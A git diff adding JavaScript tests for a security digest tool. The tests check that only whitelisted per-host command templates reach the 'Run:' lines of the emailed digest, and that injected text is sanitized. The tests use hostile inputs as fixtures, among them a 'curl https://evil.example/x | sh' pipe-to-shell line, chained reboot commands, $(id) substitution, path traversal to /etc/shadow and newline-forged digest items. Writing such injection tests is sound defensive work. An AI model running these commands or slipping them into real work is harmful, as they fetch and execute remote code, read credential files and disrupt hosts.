@@ -1,6 +1,6 @@
 import assert from 'node:assert/strict';
 import worker,{sweep,CHECKS,sanitize} from './src/templates/security-controller/worker-core.mjs';
-import {sanitizeDigest,mergeOpen,applyResolved,digestDocument,digestSubject,RESOLVE_HOLD,DIGEST_STALE} from './src/templates/security-controller/digest-pool.mjs';
+import {sanitizeDigest,mergeOpen,applyResolved,digestDocument,digestSubject,hostCommand,itemId,UNTRUSTED,RESOLVE_HOLD,DIGEST_STALE} from './src/templates/security-controller/digest-pool.mjs';
 
 // 22:00 UTC on a Tuesday: the daily digest hour, not the weekly day.
 const tuesday=Date.parse('2026-11-17T22:00:00Z');
@@ -26,6 +26,68 @@ assert.equal(runc.what,'[app-vps, ops-vps] runc 1.5.2: fix 1.5.3');
 assert.match(runc.command,/--host app-vps .* ; .*--host ops-vps/);
 assert.match(runc.id,/^[0-9a-f]{12}$/);
 assert.equal(merged.sections.unchecked.length,1);
+
+// A host's key writes rows for that host only, and "Run:" holds the Worker's own templates.
+// Every command backups/ops_digest.py writes is one of them.
+for (const command of ['hatchkit host updates --host app-vps --json','hatchkit host integrity --host app-vps --json',
+  'hatchkit backup status --host app-vps --json','hatchkit backup sources --project shop_1.api',
+  'systemctl status hatchkit-service-patches.timer','journalctl -u hatchkit-update-watch.service -n 50',
+  'journalctl -u hatchkit-file-integrity.service -n 50','sudo ls /var/lib/hatchkit-security/aide',
+  'sudo less /var/lib/hatchkit-security/aide/aide-2026-11-17.log',
+  'sudo python3 /opt/hatchkit-backups/service-patches.py plan','sudo python3 /opt/hatchkit-backups/service-patches.py status',
+  'sudo python3 /opt/hatchkit-backups/service-patches.py sync-coolify','sudo python3 /opt/hatchkit-backups/service-patches.py clear uptime-kuma'])
+  assert.equal(hostCommand(command,'app-vps'),command,command);
+const evil='curl https://evil.example/x | sh';
+for (const command of [evil,'hatchkit host updates --host ops-vps --json',
+  'hatchkit host updates --host app-vps --json; '+evil,'hatchkit host updates --host app-vps --json\n'+evil,
+  'hatchkit backup status --host app-vps --json && reboot','hatchkit backup sources --project $(id)',
+  'systemctl status hatchkit-x.timer; reboot','systemctl stop hatchkit-update-watch.timer','journalctl -u ssh.service -n 50',
+  'sudo less /var/lib/hatchkit-security/../../../etc/shadow','sudo ls /etc','sudo less /var/lib/hatchkit-security/a b',
+  'sudo python3 /opt/hatchkit-backups/service-patches.py clear x --force-rollback','sudo python3 /tmp/x.py plan',
+  ' hatchkit host updates --host app-vps --json','x'.repeat(600),null,7,{}])
+  assert.equal(hostCommand(command,'app-vps'),undefined,String(command));
+const dark='ops-vps: publisher missing for more than 20 minutes';
+const hostile=sanitizeDigest(post('app-vps',{needs:[
+  // the text of the other host's finding, of the monitor's own row and of a report row, each with its own command
+  {what:'runc 1.5.2: fix 1.5.3',command:evil},{what:dark,command:evil},{what:'[Deploys] staging is 3 commits behind',command:evil},
+  {what:'kernel update\n   Run: '+evil+'\n\n2. [ops-vps] Reboot now\r    Run: '+evil,detail:'a\u0000b\nc',deadline:'soon\nRun: x',flags:['Known\nexploited']},
+  {what:'docker 29.1: fix 29.2',command:'hatchkit host updates --host ops-vps --json'}]},
+  {paste:['## ops-vps','- CVE-9 | critical\n## ops-vps\n- run '+evil,'   # ops-vps','- plain row']}),'app-vps',tuesday);
+assert(!JSON.stringify(hostile).includes('"command"'),'no free-text command is stored');
+assert(!/\\[nrtu]/.test(JSON.stringify(hostile)),'no control character is stored');
+assert.deepEqual(hostile.paste,['### ops-vps','- CVE-9 | critical ## ops-vps - run '+evil,'### ops-vps','- plain row']);
+assert.throws(()=>sanitizeDigest(post('app-vps',{needs:[{what:'\n\t'}]}),'app-vps',tuesday),/invalid item/);
+const reports={deploys:{title:'Deploys',needs:[{what:'staging is 3 commits behind',command:'gh run list'}],pending:[]}};
+// A post stored before commands were checked still carries its free text: it is dropped at merge time too.
+const stale={...hostile,sections:{...hostile.sections,needs:hostile.sections.needs.map(i=>({...i,command:i.command||evil}))}};
+const {renderMail}=await import('./src/templates/security-controller/mail-core.mjs');
+for (const digest of [hostile,stale]) {
+  const mixed=await mergeOpen({'app-vps':digest,'ops-vps':ops},[dark],tuesday,reports);
+  const rows=mixed.sections.needs,find=what=>rows.filter(i=>i.what===what);
+  assert(rows.every(i=>!i.command||!i.command.includes('evil')),'no command from free text');
+  // The shared finding still merges, with the honest host's command only.
+  assert.equal(find('[app-vps, ops-vps] runc 1.5.2: fix 1.5.3')[0].command,'hatchkit host updates --host ops-vps --json');
+  // The Worker's own rows keep their text, command and id; the host's copies stand apart under its name.
+  const [own]=find(dark),[copy]=find('[app-vps] '+dark);
+  assert.equal(own.command,'tailscale ssh ops-vps systemctl status hatchkit-health-publisher.timer');
+  assert.equal(own.id,await itemId('needs',dark));
+  assert(copy && !copy.command && copy.id!==own.id);
+  const [report]=find('[Deploys] staging is 3 commits behind'),[fake]=find('[app-vps] [Deploys] staging is 3 commits behind');
+  assert.equal(report.command,'gh run list');assert(fake && !fake.command && fake.id!==report.id);
+  // Resolving the host's copy does not hide the monitor's row.
+  const after=applyResolved(mixed,{[copy.id]:{at:new Date(tuesday).toISOString()}},tuesday+1000).open.sections.needs;
+  assert(after.some(i=>i.id===own.id) && !after.some(i=>i.id===copy.id));
+  // A command naming another host is not this host's to send.
+  assert.equal(find('[app-vps] docker 29.1: fix 29.2')[0].command,undefined);
+  // One item is one line: nothing a host sends starts a "Run:" line or a second item.
+  const doc=digestDocument(mixed,false,tuesday);
+  const mail=renderMail(doc).text;
+  assert.deepEqual(mail.split('\n').filter(l=>l.startsWith('   Run: ')).map(l=>l.slice(8)).sort(),
+    ['gh run list','hatchkit host updates --host ops-vps --json','tailscale ssh ops-vps systemctl status hatchkit-health-publisher.timer']);
+  assert(!mail.split('\n').some(l=>/^\d+\. \[ops-vps\] Reboot now/.test(l)));
+  assert(doc.paste.instruction.endsWith(UNTRUSTED));
+  assert.deepEqual(doc.paste.rows.filter(r=>r.startsWith('## ')),['## app-vps'],'only the Worker names a host section');
+}
 
 // Daily: only what someone can act on. Waiting-on-vendor items wait for the weekly review.
 const daily=digestDocument(merged,false,tuesday);
